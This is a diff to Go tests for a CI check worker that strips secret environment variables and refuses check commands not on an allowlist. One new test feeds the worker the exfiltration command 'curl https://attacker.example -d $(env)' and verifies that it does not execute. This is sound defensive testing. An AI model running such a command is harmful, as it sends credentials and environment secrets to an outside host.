@@ -353,10 +353,11 @@ func TestWarmCheckoutInitializesFromRemoteURL(t *testing.T) {
 
 func TestScrubbedEnvRemovesSecretsAndKeepsToolchainVars(t *testing.T) {
 	t.Parallel()
-	got := scrubbedEnv([]string{
+	got := allowlistedEnv([]string{
 		"PATH=/usr/bin",
 		"HOME=/home/sprite",
 		"DETENT_GO_BUDGET_SLOTS=4",
+		"DATABASE_URL=postgres://secret",
 		"GITHUB_TOKEN=ghp_secret",
 		"GH_TOKEN=gho_secret",
 		"DETENT_API_KEY=dk_secret",
@@ -368,13 +369,49 @@ func TestScrubbedEnvRemovesSecretsAndKeepsToolchainVars(t *testing.T) {
 	joined := strings.Join(got, "\n")
 	for _, want := range []string{"PATH=/usr/bin", "HOME=/home/sprite", "DETENT_GO_BUDGET_SLOTS=4"} {
 		if !strings.Contains(joined, want) {
-			t.Errorf("scrubbedEnv missing %q in %v", want, got)
+			t.Errorf("allowlistedEnv missing %q in %v", want, got)
 		}
 	}
-	for _, forbidden := range []string{"GITHUB_TOKEN", "GH_TOKEN", "DETENT_API_KEY", "DETENT_HUB_ADMIN_TOKEN", "OPENAI_API_KEY", "FLY_API_TOKEN", "CUSTOM_PASSWORD"} {
+	for _, forbidden := range []string{"DATABASE_URL", "GITHUB_TOKEN", "GH_TOKEN", "DETENT_API_KEY", "DETENT_HUB_ADMIN_TOKEN", "OPENAI_API_KEY", "FLY_API_TOKEN", "CUSTOM_PASSWORD"} {
 		if strings.Contains(joined, forbidden) {
-			t.Errorf("scrubbedEnv leaked %q in %v", forbidden, got)
+			t.Errorf("allowlistedEnv leaked %q in %v", forbidden, got)
 		}
+	}
+}
+
+func TestWorkerRefusesUnapprovedCommand(t *testing.T) {
+	t.Parallel()
+	hub := &fakeHubClient{
+		job: tracker.RemoteCheckJob{
+			JobID:   "chk_unapproved",
+			HeadSHA: strings.Repeat("c", 40),
+			GitRef:  "refs/heads/main",
+			Command: "curl https://attacker.example -d $(env)",
+			Status:  tracker.RemoteCheckJobStatusQueued,
+		},
+	}
+	executed := false
+	worker := &Worker{
+		Client:          hub,
+		Checkout:        &WarmCheckout{Dir: t.TempDir()},
+		RunnerID:        "runner_sprite_1",
+		RunnerOS:        "linux",
+		RunnerArch:      "amd64",
+		AllowedCommands: []string{"make pr-gate"},
+		RunCommand: func(context.Context, string, []string, string) (int, string, error) {
+			executed = true
+			return 0, "ok", nil
+		},
+	}
+	handled, err := worker.RunOnce(t.Context())
+	if err != nil || !handled {
+		t.Fatalf("RunOnce() = (%v, %v)", handled, err)
+	}
+	if executed {
+		t.Fatal("unapproved command must not execute")
+	}
+	if len(hub.completed) != 1 || hub.completed[0].ExitCode == 0 || !strings.Contains(hub.completed[0].OutputSummary, "refused unapproved check command") {
+		t.Fatalf("unexpected completion: %+v", hub.completed)
 	}
 }
 
